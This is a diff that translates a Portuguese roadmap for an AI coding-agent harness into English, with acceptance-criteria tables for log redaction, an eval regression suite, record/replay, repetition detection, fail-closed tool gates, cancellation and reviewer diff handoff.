+- **Files:** W1-T1: `src/kernel/loop.ts` (only the two emits). W1-T5: `src/kernel/events.ts`, `src/kernel/redact.ts` (new), `src/observability/langfuse.ts`, `src/workers/runner.ts`.
+- **Effort** P–M · **Risk** less material for debugging → opt-in; Langfuse and the TUI read `llm_call` (TUI only tokens: `src/tui/providers.ts:121,253`) · **P0**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q09.1 | Por padrão `llm_call`/`llm_error` não têm `input` nem `output` | `test/kernel/loop.test.ts` "Q09.1"; `jq 'select(.input)' events.jsonl` vazio |
-| Q09.2 | Chave plantada num `tool_result` dá 0 ocorrências no `events.jsonl` | `test/kernel/events.test.ts` "Q09.2" |
-| Q09.3 | `HX_LOG_PAYLOADS=1` grava payload, ainda redigido | `loop.test.ts` "Q09.3" |
-| Q09.4 | Langfuse funciona sem payload e só recebe payload com opt-in | `test/observability/langfuse.test.ts` "Q09.4" |
-| Q09.5 | Existe uma única implementação de redação | inspeção: `grep -rn "function redactForEvent" src` = 1, em `src/kernel/redact.ts` |
-| Q09.6 | `EventLog` sem `emit` não cria diretório | `events.test.ts` "Q09.6" |
-| Q09.7 | Tamanho do `events.jsonl` cresce linearmente: 50 chamadas com histórico crescente < 2× a soma dos tamanhos dos eventos sem payload | `loop.test.ts` "Q09.7" |
+| Q09.1 | By default `llm_call`/`llm_error` have neither `input` nor `output` | `test/kernel/loop.test.ts` "Q09.1"; `jq 'select(.input)' events.jsonl` empty |
+| Q09.2 | A key planted in a `tool_result` gives 0 occurrences in `events.jsonl` | `test/kernel/events.test.ts` "Q09.2" |
+| Q09.3 | `HX_LOG_PAYLOADS=1` records the payload, still redacted | `loop.test.ts` "Q09.3" |
+| Q09.4 | Langfuse works without the payload and only receives the payload with opt-in | `test/observability/langfuse.test.ts` "Q09.4" |
+| Q09.5 | There is a single redaction implementation | inspection: `grep -rn "function redactForEvent" src` = 1, in `src/kernel/redact.ts` |
+| Q09.6 | `EventLog` without `emit` does not create a directory | `events.test.ts` "Q09.6" |
+| Q09.7 | The size of `events.jsonl` grows linearly: 50 calls with a growing history < 2× the sum of the sizes of the events without payload | `loop.test.ts` "Q09.7" |
 
-### Onda 2 — medir
+### Wave 2 — measure
 
-#### Q10 · Higiene das eager skills e do diretório de runs
-- **Origem:** H14; RC-P1-13; RC-P1-12 (aviso de `<projeto>/.ai/runs` versionado). **Problema:** `withEagerSkills` emite `eager_skill_missing` a cada fase (`machine.ts:184-190`); todo run da demo o emite; o perfil `main` afirma "a skill `tdd` está carregada".
-- **Proposta:** `hx doctor` lista eager skills ausentes por perfil (exit ≠ 0) e avisa quando `<projeto>/.ai/runs` é rastreado pelo git; o run avisa uma vez antes da primeira fase; `[skills].strict_eager = true` aborta antes do LLM; perfis vanilla referenciam skills de forma condicional.
-- **Arquivos:** `src/cli.ts` (`doctor`), `src/orchestrator/machine.ts`, `src/skills/*`, `src/config/index.ts` (chave `strict_eager`), `.ai/agents/*.md`.
-- **Esforço** P · **Risco** nenhum · **P1**
+#### Q10 · Hygiene of eager skills and of the runs directory
+- **Origin:** H14; RC-P1-13; RC-P1-12 (warning about a versioned `<projeto>/.ai/runs`). **Problem:** `withEagerSkills` emits `eager_skill_missing` on every phase (`machine.ts:184-190`); every demo run emits it; the `main` profile states "a skill `tdd` está carregada".
+- **Proposal:** `hx doctor` lists missing eager skills per profile (exit ≠ 0) and warns when `<projeto>/.ai/runs` is tracked by git; the run warns once before the first phase; `[skills].strict_eager = true` aborts before the LLM; vanilla profiles reference skills conditionally.
+- **Files:** `src/cli.ts` (`doctor`), `src/orchestrator/machine.ts`, `src/skills/*`, `src/config/index.ts` (key `strict_eager`), `.ai/agents/*.md`.
+- **Effort** P · **Risk** none · **P1**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q10.1 | `doctor` lista eager skills ausentes por perfil, exit ≠ 0 | `test/cli.test.ts` "Q10.1" com fixture |
-| Q10.2 | `eager_skill_missing` sai uma vez por run, antes da primeira fase | `test/orchestrator/e2e-fake-llm.test.ts` "Q10.2" |
-| Q10.3 | `strict_eager = true` aborta com `failureClass = config` e 0 chamadas de LLM | mesmo arquivo "Q10.3" |
-| Q10.4 | `doctor` avisa se `<projeto>/.ai/runs` está rastreado | `cli.test.ts` "Q10.4" em repo temporário |
-| Q10.5 | Nenhum perfil em `.ai/agents/` afirma skill "carregada" incondicionalmente | `grep -n "está carregada" .ai/agents/*.md` vazio |
+| Q10.1 | `doctor` lists missing eager skills per profile, exit ≠ 0 | `test/cli.test.ts` "Q10.1" with a fixture |
+| Q10.2 | `eager_skill_missing` goes out once per run, before the first phase | `test/orchestrator/e2e-fake-llm.test.ts` "Q10.2" |
+| Q10.3 | `strict_eager = true` aborts with `failureClass = config` and 0 LLM calls | same file "Q10.3" |
+| Q10.4 | `doctor` warns if `<projeto>/.ai/runs` is tracked | `cli.test.ts` "Q10.4" in a temporary repo |
+| Q10.5 | No profile in `.ai/agents/` states a skill is "carregada" unconditionally | `grep -n "está carregada" .ai/agents/*.md` empty |
 
-#### Q11 · `hx eval`: suíte de regressão com oráculo e baseline
-- **Origem:** H05; RC-P1-7; Top 10 (1º item, confirmado pelos dois relatórios). **Problema:** nada mede mudança de prompt/loop; o commit `31b71f3` entrou sem run que o validasse. Gates passam num no-op (run `20261003T135347`), logo `outcome` não é oráculo (D5).
-- **Proposta:** `evals/<id>/` com `task.md` (formato TAREFA.md), `repo@sha` (salas 01–05 do `os-study-planner` num commit fixo) e `check.sh`; `hx eval <suite> --repeat k` roda cada tarefa num worktree descartável e grava JSONL por tentativa (`pass`, `outcome`, `failureClass`, `usdEquivalent`, `tokens`, `tokensCached`, `iterations`, `wall_s`, erros por ferramenta). Resumo: pass@1, pass^k, custo por tarefa resolvida; `provider`/`config` fora do denominador; comparador A×B com intervalo bootstrap e "dentro do ruído". Baseline em `evals/baselines/`.
-- **Arquivos:** `src/eval/*` (novo), `src/cli-commands/eval.ts` (novo), `evals/` (novo), `evals/baselines/` (novo). A linha de dispatch em `src/cli.ts` fica com W2-T3.
-- **Esforço** M (5 tarefas) · **Risco** custo e variância → k=3, commit fixo · **P0** (A9)
+#### Q11 · `hx eval`: regression suite with oracle and baseline
+- **Origin:** H05; RC-P1-7; Top 10 (1st item, confirmed by both reports). **Problem:** nothing measures a prompt/loop change; commit `31b71f3` went in without a run validating it. Gates pass on a no-op (run `20261003T135347`), so `outcome` is not an oracle (D5).
+- **Proposal:** `evals/<id>/` with `task.md` (TAREFA.md format), `repo@sha` (rooms 01–05 of `os-study-planner` at a fixed commit) and `check.sh`; `hx eval <suite> --repeat k` runs each task in a disposable worktree and writes JSONL per attempt (`pass`, `outcome`, `failureClass`, `usdEquivalent`, `tokens`, `tokensCached`, `iterations`, `wall_s`, errors per tool). Summary: pass@1, pass^k, cost per solved task; `provider`/`config` out of the denominator; A×B comparator with a bootstrap interval and "within the noise". Baseline in `evals/baselines/`.
+- **Files:** `src/eval/*` (new), `src/cli-commands/eval.ts` (new), `evals/` (new), `evals/baselines/` (new). The dispatch line in `src/cli.ts` stays with W2-T3.
+- **Effort** M (5 tasks) · **Risk** cost and variance → k=3, fixed commit · **P0** (A9)
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q11.1 | `hx eval smoke --repeat 3` roda 5 tarefas e grava `evals/results/<ts>.jsonl` com os campos listados | teste de unidade com LLM falso + execução manual de 2 tarefas |
-| Q11.2 | Cada `check.sh` falha no repo inicial | `hx eval smoke --check-oracles` sai com todas as tarefas exit ≠ 0 |
-| Q11.3 | O veredito não chama LLM | inspeção de `src/eval/` + teste com contador de chamadas = 0 no veredito |
-| Q11.4 | `provider` e `config` saem do denominador e aparecem à parte | teste do resumo "Q11.4" |
-| Q11.5 | Comparador marca regressão > 1 tarefa ou > 25% em USD, e "dentro do ruído" pelo bootstrap | `test/eval/compare.test.ts` "Q11.5" com amostras sintéticas |
-| Q11.6 | Resumo traz taxa de `edit_file` com ERRO e `run_command` BLOQUEADO | inspeção do resumo (decide Q26/Q28) |
-| Q11.7 | Baseline k=3 versionado em `evals/baselines/` | o arquivo existe no commit |
+| Q11.1 | `hx eval smoke --repeat 3` runs 5 tasks and writes `evals/results/<ts>.jsonl` with the listed fields | unit test with a fake LLM + manual run of 2 tasks |
+| Q11.2 | Each `check.sh` fails on the initial repo | `hx eval smoke --check-oracles` exits with every task exit ≠ 0 |
+| Q11.3 | The verdict does not call an LLM | inspection of `src/eval/` + test with call counter = 0 in the verdict |
+| Q11.4 | `provider` and `config` leave the denominator and appear separately | summary test "Q11.4" |
+| Q11.5 | The comparator flags a regression > 1 task or > 25% in USD, and "within the noise" by bootstrap | `test/eval/compare.test.ts` "Q11.5" with synthetic samples |
+| Q11.6 | The summary carries the rate of `edit_file` with ERRO and `run_command` BLOQUEADO | inspection of the summary (decides Q26/Q28) |
+| Q11.7 | k=3 baseline versioned in `evals/baselines/` | the file exists in the commit |
 
-#### Q12 · Cache medido e prefixo estável
-- **Origem:** H07 c1–c3; Júri D11. **Problema:** nenhum `cached_tokens` em `src/` (Q06 passa a ler); sem `cacheHitRate` não se sabe se o reenvio é barato.
-- **Proposta:** `report.spend.cacheHitRate`; teste de snapshot garantindo prefixo idêntico entre iterações sem compactação (steering e avisos já são anexados ao fim, `loop.ts:264-268,395`).
-- **Arquivos:** `src/kernel/budget.ts` (agregado), `test/kernel/loop.test.ts`.
-- **Esforço** P–M · **Risco** CLIProxy pode não repassar cache (lacuna L6) · **P1**
+#### Q12 · Measured cache and stable prefix
+- **Origin:** H07 c1–c3; Júri D11. **Problem:** no `cached_tokens` in `src/` (Q06 starts reading it); without `cacheHitRate` one cannot know whether resending is cheap.
+- **Proposal:** `report.spend.cacheHitRate`; a snapshot test guaranteeing an identical prefix between iterations without compaction (steering and warnings are already appended at the end, `loop.ts:264-268,395`).
+- **Files:** `src/kernel/budget.ts` (aggregate), `test/kernel/loop.test.ts`.
+- **Effort** P–M · **Risk** CLIProxy may not pass on the cache (gap L6) · **P1**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
 | Q12.1 | `report.spend.cacheHitRate` = `tokensCached / inputTokens` | `test/kernel/budget.test.ts` "Q12.1" |
-| Q12.2 | Sem compactação, mensagens da iteração i são prefixo byte a byte das de i+1 | `loop.test.ts` "Q12.2" (snapshot) |
-| Q12.3 | Num run real via CLIProxy, `cachedInputTokens` aparece ≠ ausente, ou a lacuna L6 é registrada como fechada negativamente | `jq` sobre `events.jsonl` de um run real |
+| Q12.2 | Without compaction, the messages of iteration i are a byte-for-byte prefix of those of i+1 | `loop.test.ts` "Q12.2" (snapshot) |
+| Q12.3 | In a real run via CLIProxy, `cachedInputTokens` appears ≠ absent, or gap L6 is recorded as closed negatively | `jq` over the `events.jsonl` of a real run |
 
-#### Q13 · Gravar e reproduzir respostas (record/replay)
-- **Origem:** H06. **Problema:** o e2e usa LLM falso escrito à mão; regredir a orquestração custa tokens reais.
-- **Proposta:** seam de transporte no `LLMClient`; `HX_RECORD=<fita>` grava pares request/response redigidos (Q09); `HX_REPLAY=<fita>` reproduz com 0 chamadas ao proxy; request divergente falha com diff. Fita testa orquestração, não prompt.
-- **Arquivos:** `src/kernel/llm.ts`, `src/kernel/tape.ts` (novo).
-- **Esforço** M · **Risco** fitas frágeis · **P1** · **Depende de:** Q09
+#### Q13 · Record and replay responses (record/replay)
+- **Origin:** H06. **Problem:** the e2e uses a hand-written fake LLM; regressing the orchestration costs real tokens.
+- **Proposal:** a transport seam in the `LLMClient`; `HX_RECORD=<fita>` records redacted request/response pairs (Q09); `HX_REPLAY=<fita>` replays with 0 calls to the proxy; a diverging request fails with a diff. The tape tests orchestration, not the prompt.
+- **Files:** `src/kernel/llm.ts`, `src/kernel/tape.ts` (new).
+- **Effort** M · **Risk** fragile tapes · **P1** · **Depends on:** Q09
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q13.1 | Replay reproduz o `report.json` (exceto timestamps) com 0 chamadas ao proxy | `test/kernel/tape.test.ts` "Q13.1" |
-| Q13.2 | Request divergente falha com diff legível | mesmo arquivo "Q13.2" (fita adulterada) |
-| Q13.3 | A fita não contém `HX_PROXY_KEY` | mesmo arquivo "Q13.3" (grep = 0) |
+| Q13.1 | Replay reproduces the `report.json` (except timestamps) with 0 calls to the proxy | `test/kernel/tape.test.ts` "Q13.1" |
+| Q13.2 | A diverging request fails with a readable diff | same file "Q13.2" (tampered tape) |
+| Q13.3 | The tape does not contain `HX_PROXY_KEY` | same file "Q13.3" (grep = 0) |
 
-#### Q14 · `hx stats` sobre o histórico de runs
-- **Origem:** H22; Júri lacuna 9. **Problema:** 54 diretórios de run, 4 com `events.jsonl`, 5 com `report.json` na demo; ninguém sabe por quê.
-- **Proposta:** agregação por perfil, modelo e fase (USD equivalente, tokens, `cacheHitRate`, `failureClass`, avisos recorrentes) e contagem de diretórios sem events/report.
-- **Arquivos:** `src/cli-commands/stats.ts` (novo); dispatch em `src/cli.ts` (W2-T3).
-- **Esforço** P · **Risco** nenhum · **P2**
+#### Q14 · `hx stats` over the run history
+- **Origin:** H22; Júri gap 9. **Problem:** 54 run directories, 4 with `events.jsonl`, 5 with `report.json` in the demo; nobody knows why.
+- **Proposal:** aggregation by profile, model and phase (equivalent USD, tokens, `cacheHitRate`, `failureClass`, recurring warnings) and a count of directories without events/report.
+- **Files:** `src/cli-commands/stats.ts` (new); dispatch in `src/cli.ts` (W2-T3).
+- **Effort** P · **Risk** none · **P2**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q14.1 | Totais de `hx stats` batem com `jq` no os-study-planner | execução manual + `test/cli-commands/stats.test.ts` "Q14.1" com fixture |
-| Q14.2 | Lista avisos presentes em ≥ 2 runs | mesmo arquivo "Q14.2" |
-| Q14.3 | Mostra quantos diretórios não têm `events.jsonl` nem `report.json` | mesmo arquivo "Q14.3" |
+| Q14.1 | `hx stats` totals match `jq` on os-study-planner | manual run + `test/cli-commands/stats.test.ts` "Q14.1" with a fixture |
+| Q14.2 | Lists warnings present in ≥ 2 runs | same file "Q14.2" |
+| Q14.3 | Shows how many directories have neither `events.jsonl` nor `report.json` | same file "Q14.3" |
 
-#### Q15 · Correlação pai/filho e orçamento do `delegate`
-- **Origem:** H21; RC-P2-16. **Problema:** `subagent.ts:43` calcula `childBudget(budget, 0.3)` só para logar `childBudgetUsd` (`:59`), mas o runner real usa `childBudgetFrom` (`machine.ts:207`): o evento mente. Eventos de filhos não carregam caminho do agente.
-- **Proposta:** logar o teto do runner efetivo; eventos de filho com `parentSpanId` e `agentPath`; hooks recebem `traceparent` no contexto.
-- **Arquivos:** `src/tools/subagent.ts`, `src/tools/team.ts`, `src/hooks/registry.ts`.
-- **Esforço** P · **Risco** baixo · **P2**
+#### Q15 · Parent/child correlation and `delegate` budget
+- **Origin:** H21; RC-P2-16. **Problem:** `subagent.ts:43` computes `childBudget(budget, 0.3)` only to log `childBudgetUsd` (`:59`), but the real runner uses `childBudgetFrom` (`machine.ts:207`): the event lies. Children's events do not carry the agent path.
+- **Proposal:** log the effective runner's ceiling; child events with `parentSpanId` and `agentPath`; hooks receive `traceparent` in the context.
+- **Files:** `src/tools/subagent.ts`, `src/tools/team.ts`, `src/hooks/registry.ts`.
+- **Effort** P · **Risk** low · **P2**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q15.1 | `delegate.childBudgetUsd` = `maxUsd` do runner filho | `test/tools/subagent.test.ts` "Q15.1" |
-| Q15.2 | Eventos de filho têm `runId`, `parentSpanId`, `agentPath` | `test/tools/team.test.ts` "Q15.2" |
-| Q15.3 | Spend dos filhos + pai = `report.spend` | `team.test.ts` "Q15.3" |
-| Q15.4 | Hooks recebem `traceparent` | `test/hooks/registry.test.ts` "Q15.4" |
+| Q15.1 | `delegate.childBudgetUsd` = the child runner's `maxUsd` | `test/tools/subagent.test.ts` "Q15.1" |
+| Q15.2 | Child events have `runId`, `parentSpanId`, `agentPath` | `test/tools/team.test.ts` "Q15.2" |
+| Q15.3 | Children's spend + parent = `report.spend` | `team.test.ts` "Q15.3" |
+| Q15.4 | Hooks receive `traceparent` | `test/hooks/registry.test.ts` "Q15.4" |
 
-### Onda 3 — robustez do loop (medida contra o baseline)
+### Wave 3 — loop robustness (measured against the baseline)
 
-#### Q16 · Detector de chamada idêntica repetida
-- **Origem:** H09. **Problema:** nada pega o mesmo `run_command`/`edit_file` falhando em sequência; o limite de exploração conta efeito, não repetição.
-- **Proposta:** módulo `src/kernel/repetition.ts`: 3 chamadas consecutivas com mesmo nome+args → aviso; 5ª → corte `repetition_limit` (desfecho `halted_no_progress`, Q01); limiar por perfil.
-- **Arquivos:** `src/kernel/repetition.ts` (novo), `src/kernel/loop.ts`.
-- **Esforço** P · **Risco** falso positivo em polling → limiar por perfil · **P1**
+#### Q16 · Detector of repeated identical calls
+- **Origin:** H09. **Problem:** nothing catches the same `run_command`/`edit_file` failing in sequence; the exploration limit counts effect, not repetition.
+- **Proposal:** module `src/kernel/repetition.ts`: 3 consecutive calls with the same name+args → warning; 5th → cut `repetition_limit` (outcome `halted_no_progress`, Q01); threshold per profile.
+- **Files:** `src/kernel/repetition.ts` (new), `src/kernel/loop.ts`.
+- **Effort** P · **Risk** false positive on polling → threshold per profile · **P1**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q16.1 | 3 repetições → aviso; 5ª → `repetition_limit` | `test/kernel/repetition.test.ts` "Q16.1" + `loop.test.ts` "Q16.1" |
-| Q16.2 | Corte aparece como evento e no `report.json` | `loop.test.ts` "Q16.2" |
-| Q16.3 | A lógica fica em `repetition.ts`, não inline no loop | inspeção |
+| Q16.1 | 3 repetitions → warning; 5th → `repetition_limit` | `test/kernel/repetition.test.ts` "Q16.1" + `loop.test.ts` "Q16.1" |
+| Q16.2 | The cut appears as an event and in `report.json` | `loop.test.ts` "Q16.2" |
+| Q16.3 | The logic lives in `repetition.ts`, not inline in the loop | inspection |
 
-#### Q17 · Turno truncado (`finish_reason`)
-- **Origem:** H11 (A7). **Problema:** `finish_reason` não é lido em nenhum lugar de `src/` (`RawPayload`/`RawChoice` em `llm.ts:17-28`); corte por `length` vira erro genérico de JSON (`registry.ts:56-61`); com gates ativos, JSON inválido vira `{}` (`loop.ts:441-446`, tratado em Q19).
-- **Proposta:** `LLMReply.finishReason` (stream e não stream); com `length`, nenhuma tool do turno executa, cada uma recebe erro sintético, `tool_call_truncated` é emitido e o modelo recebe "resposta cortada; reenvie menor" até K vezes; perfis com `require_completion: true` só encerram com `complete_task{summary}`.
-- **Arquivos:** W3-T2: `src/kernel/llm.ts`. W3-T1: `src/kernel/loop.ts`, `src/subagents/profiles.ts` (campo `require_completion`).
-- **Esforço** P · **Risco** baixo · **P1**
+#### Q17 · Truncated turn (`finish_reason`)
+- **Origin:** H11 (A7). **Problem:** `finish_reason` is not read anywhere in `src/` (`RawPayload`/`RawChoice` in `llm.ts:17-28`); a cut by `length` becomes a generic JSON error (`registry.ts:56-61`); with gates active, invalid JSON becomes `{}` (`loop.ts:441-446`, handled in Q19).
+- **Proposal:** `LLMReply.finishReason` (stream and non-stream); with `length`, no tool of the turn executes, each one receives a synthetic error, `tool_call_truncated` is emitted and the model receives "resposta cortada; reenvie menor" up to K times; profiles with `require_completion: true` only end with `complete_task{summary}`.
+- **Files:** W3-T2: `src/kernel/llm.ts`. W3-T1: `src/kernel/loop.ts`, `src/subagents/profiles.ts` (field `require_completion`).
+- **Effort** P · **Risk** low · **P1**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q17.1 | `LLMReply.finishReason` exposto em stream e fora dele | `test/kernel/llm.test.ts` "Q17.1" |
-| Q17.2 | `finishReason=length` não executa tools, emite `tool_call_truncated` e o FS não muda | `loop.test.ts` "Q17.2" |
-| Q17.3 | `require_completion: true` não encerra sem `complete_task` (evento `completion_nudge`) | `loop.test.ts` "Q17.3" |
+| Q17.1 | `LLMReply.finishReason` exposed in stream and outside it | `test/kernel/llm.test.ts` "Q17.1" |
+| Q17.2 | `finishReason=length` does not execute tools, emits `tool_call_truncated` and the FS does not change | `loop.test.ts` "Q17.2" |
+| Q17.3 | `require_completion: true` does not end without `complete_task` (event `completion_nudge`) | `loop.test.ts` "Q17.3" |
 
-#### Q18 · Orçamento visível ao modelo
-- **Origem:** H13. **Problema:** o reviewer foi cortado por `agent_max_iterations` sem aviso (run `20261001T230914`).
-- **Proposta:** a partir de 50% de `maxIterations`, anexar `<budget>i/N iterações</budget>` ao fim, sem reescrever o prefixo.
-- **Arquivos:** `src/kernel/loop.ts`.
-- **Esforço** P · **Risco** apressar o fim → medir na Q11 · **P1**
+#### Q18 · Budget visible to the model
+- **Origin:** H13. **Problem:** the reviewer was cut by `agent_max_iterations` without warning (run `20261001T230914`).
+- **Proposal:** from 50% of `maxIterations`, append `<budget>i/N iterações</budget>` at the end, without rewriting the prefix.
+- **Files:** `src/kernel/loop.ts`.
+- **Effort** P · **Risk** rushing the end → measure in Q11 · **P1**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q18.1 | Turnos ≥ 50% recebem o bloco `<budget>` | `loop.test.ts` "Q18.1" |
-| Q18.2 | Q12.2 continua verde | `loop.test.ts` "Q12.2" |
+| Q18.1 | Turns ≥ 50% receive the `<budget>` block | `loop.test.ts` "Q18.1" |
+| Q18.2 | Q12.2 stays green | `loop.test.ts` "Q12.2" |
 
-#### Q19 · Gates com falha fechada explícita
-- **Origem:** H10 (A10). **Problema:** `checkToolCall` (`hooks/registry.ts:68-80`) não captura exceção; JSON inválido vira `{}` antes do gate (`loop.ts:441-446`).
-- **Proposta:** exceção num gate **nega** a tool, emite `hook_failed_closed`, o run continua; com gates ativos, JSON inválido devolve o mesmo `ERRO: argumentos não são JSON válido` sem chamar o gate; `failOpen: true` só por hook declarado.
-- **Arquivos:** W3-T3: `src/hooks/registry.ts`, `src/hooks/loader.ts`. W3-T1: `src/kernel/loop.ts` (trecho de parse).
-- **Esforço** P · **Risco** baixo · **P1**
+#### Q19 · Gates with explicit fail-closed
+- **Origin:** H10 (A10). **Problem:** `checkToolCall` (`hooks/registry.ts:68-80`) does not catch exceptions; invalid JSON becomes `{}` before the gate (`loop.ts:441-446`).
+- **Proposal:** an exception in a gate **denies** the tool, emits `hook_failed_closed`, the run continues; with gates active, invalid JSON returns the same `ERRO: argumentos não são JSON válido` without calling the gate; `failOpen: true` only for a declared hook.
+- **Files:** W3-T3: `src/hooks/registry.ts`, `src/hooks/loader.ts`. W3-T1: `src/kernel/loop.ts` (parse section).
+- **Effort** P · **Risk** low · **P1**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q19.1 | Gate que lança → tool negada, `hook_failed_closed`, run continua | `test/hooks/registry.test.ts` "Q19.1" |
-| Q19.2 | Com gates, JSON inválido devolve o ERRO padrão e o gate não é chamado | `loop.test.ts` "Q19.2" |
-| Q19.3 | `failOpen: true` só aceito em hook declarado | `test/hooks/loader.test.ts` "Q19.3" |
+| Q19.1 | A gate that throws → tool denied, `hook_failed_closed`, run continues | `test/hooks/registry.test.ts` "Q19.1" |
+| Q19.2 | With gates, invalid JSON returns the standard ERRO and the gate is not called | `loop.test.ts` "Q19.2" |
+| Q19.3 | `failOpen: true` only accepted on a declared hook | `test/hooks/loader.test.ts` "Q19.3" |
 
-#### Q20 · Cancelamento dentro da tool e deadline do run
-- **Origem:** H12 (restante, A4). **Problema:** o cancelamento só é checado no início da iteração (`loop.ts:198`); `maxWallSeconds` (`budget.ts:177`) idem; `Operations.run(cmd, timeoutS)` não aceita sinal (`local.ts:22`).
-- **Proposta:** `Operations.run(cmd, timeoutS, signal?)`; `ToolRegistry.call` repassa um contexto com `signal` e `deadline`; o timeout efetivo do comando é `min(timeoutS, deadline restante)`; cancelar mata o grupo (Q05) e emite `tool_aborted`; estourar o wall-clock dá `outcome = time_limit` (`failureClass = budget`).
-- **Arquivos:** W3-T4: `src/operations/*.ts`, `src/tools/registry.ts`, `src/tools/shell.ts`, `src/tools/subagent.ts`, `src/tools/team.ts`. W3-T1: `src/kernel/loop.ts` (passa o contexto).
-- **Esforço** M · **Risco** órfãos em ssh/docker → teste por backend · **P1**
+#### Q20 · Cancellation inside the tool and run deadline
+- **Origin:** H12 (remainder, A4). **Problem:** cancellation is only checked at the start of the iteration (`loop.ts:198`); `maxWallSeconds` (`budget.ts:177`) likewise; `Operations.run(cmd, timeoutS)` does not accept a signal (`local.ts:22`).
+- **Proposal:** `Operations.run(cmd, timeoutS, signal?)`; `ToolRegistry.call` passes on a context with `signal` and `deadline`; the command's effective timeout is `min(timeoutS, deadline restante)`; cancelling kills the group (Q05) and emits `tool_aborted`; exceeding the wall clock gives `outcome = time_limit` (`failureClass = budget`).
+- **Files:** W3-T4: `src/operations/*.ts`, `src/tools/registry.ts`, `src/tools/shell.ts`, `src/tools/subagent.ts`, `src/tools/team.ts`. W3-T1: `src/kernel/loop.ts` (passes the context).
+- **Effort** M · **Risk** orphans in ssh/docker → test per backend · **P1**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q20.1 | Cancelar durante `run_command("sleep 60")` mata o filho em ≤ 2 s e emite `tool_aborted` | `loop.test.ts` "Q20.1"; `pgrep` vazio |
-| Q20.2 | `max_wall_seconds` estourado durante uma tool encerra com `outcome = time_limit` | `test/workflows/runner.test.ts` "Q20.2" com relógio falso |
-| Q20.3 | Filhos de `delegate`/`spawn_team` herdam o deadline restante | `test/tools/subagent.test.ts` "Q20.3" |
+| Q20.1 | Cancelling during `run_command("sleep 60")` kills the child in ≤ 2 s and emits `tool_aborted` | `loop.test.ts` "Q20.1"; `pgrep` empty |
+| Q20.2 | `max_wall_seconds` exceeded during a tool ends with `outcome = time_limit` | `test/workflows/runner.test.ts` "Q20.2" with a fake clock |
+| Q20.3 | Children of `delegate`/`spawn_team` inherit the remaining deadline | `test/tools/subagent.test.ts` "Q20.3" |
 
-#### Q21 · Feedback dos portões com a cauda
-- **Origem:** RC-P1-10. **Problema:** `gates.ts:76` guarda os primeiros 6000 chars (`:5`); a falha de teste costuma estar no fim. O `run_command` já faz cabeça+cauda (`shell.ts:44-46`).
-- **Proposta:** extrair linhas de falha (`fail`, `error`, `✗`) até N linhas; fallback cabeça+cauda.
-- **Arquivos:** `src/validation/gates.ts`.
-- **Esforço** P · **Risco** baixo · **P1**
+#### Q21 · Gate feedback with the tail
+- **Origin:** RC-P1-10. **Problem:** `gates.ts:76` keeps the first 6000 chars (`:5`); the test failure is usually at the end. `run_command` already does head+tail (`shell.ts:44-46`).
+- **Proposal:** extract failure lines (`fail`, `error`, `✗`) up to N lines; fallback head+tail.
+- **Files:** `src/validation/gates.ts`.
+- **Effort** P · **Risk** low · **P1**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q21.1 | Saída de 50k chars com a falha nas últimas linhas inclui a falha em `feedback()` | `test/validation/gates.test.ts` "Q21.1" |
+| Q21.1 | A 50k-char output with the failure in the last lines includes the failure in `feedback()` | `test/validation/gates.test.ts` "Q21.1" |
 
-#### Q22 · CORRECT com handoff
-- **Origem:** RC-P1-11. **Problema:** `implement.ts:83-86` e o legado (`machine.ts:517`, mesmo `runner.run`) chamam o agente com prompt novo, sem diff: o agente reexplora.
-- **Proposta:** `extraContext` do CORRECT com `git diff --stat`, diff com teto, resumo de `NOTES.md` e o feedback.
-- **Arquivos:** `src/workflows/implement.ts`, `src/orchestrator/machine.ts`, `src/orchestrator/handoff.ts` (novo, compartilhado com Q23/Q24).
-- **Esforço** P · **Risco** baixo · **P1**
+#### Q22 · CORRECT with handoff
+- **Origin:** RC-P1-11. **Problem:** `implement.ts:83-86` and the legacy path (`machine.ts:517`, same `runner.run`) call the agent with a new prompt, without the diff: the agent re-explores.
+- **Proposal:** CORRECT's `extraContext` with `git diff --stat`, a capped diff, a summary of `NOTES.md` and the feedback.
+- **Files:** `src/workflows/implement.ts`, `src/orchestrator/machine.ts`, `src/orchestrator/handoff.ts` (new, shared with Q23/Q24).
+- **Effort** P · **Risk** low · **P1**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q22.1 | A instrução do CORRECT contém o diff atual (com teto) | `test/workflows/runner.test.ts` "Q22.1" inspecionando mensagens |
-| Q22.2 | Mediana de iterações do CORRECT cai contra o baseline | comparação A×B da Q11 |
+| Q22.1 | The CORRECT instruction contains the current diff (capped) | `test/workflows/runner.test.ts` "Q22.1" inspecting messages |
+| Q22.2 | The median of CORRECT iterations drops against the baseline | Q11's A×B comparison |
 
-#### Q23 · Reviewer com diff injetado
-- **Origem:** RC-P0-4(b). **Problema:** o prompt do reviewer (`machine.ts:771`) só diz "Revise o diff atual"; no run `20261003T135347` o reviewer gastou > 20 `run_command` procurando o diff.
-- **Proposta:** diff e `--stat` calculados via `Operations` e injetados no prompt com teto de chars.
-- **Arquivos:** `src/orchestrator/machine.ts`, `src/orchestrator/handoff.ts`.
-- **Esforço** P · **Risco** baixo · **P1**
+#### Q23 · Reviewer with injected diff
+- **Origin:** RC-P0-4(b). **Problem:** the reviewer's prompt (`machine.ts:771`) only says "Revise o diff atual"; in run `20261003T135347` the reviewer spent > 20 `run_command` looking for the diff.
+- **Proposal:** diff and `--stat` computed via `Operations` and injected into the prompt with a char ceiling.
+- **Files:** `src/orchestrator/machine.ts`, `src/orchestrator/handoff.ts`.
